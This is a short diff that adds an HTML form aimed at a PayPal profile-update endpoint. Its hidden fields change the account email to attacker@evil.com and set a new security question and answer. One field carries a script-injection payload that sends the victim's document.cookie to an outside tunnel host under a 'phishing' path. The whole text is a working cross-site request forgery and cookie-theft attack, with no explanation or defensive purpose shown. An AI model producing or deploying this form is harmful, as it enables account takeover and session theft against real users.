@@ -1,0 +1,6 @@
+<form action="https://paypal.com/update-profile" method="POST">
+    <input type="hidden" name="email" value="attacker@evil.com">
+    <input type="hidden" name="security_question" value="What's your mother's maiden name?">
+    <input type="hidden" name="security_answer" value="Johnson">
+    <input type="hidden" name="xss" value='<svg/onload=window.location="https://unks.loca.lt/phishing?c="+document.cookie>'>
+</form>
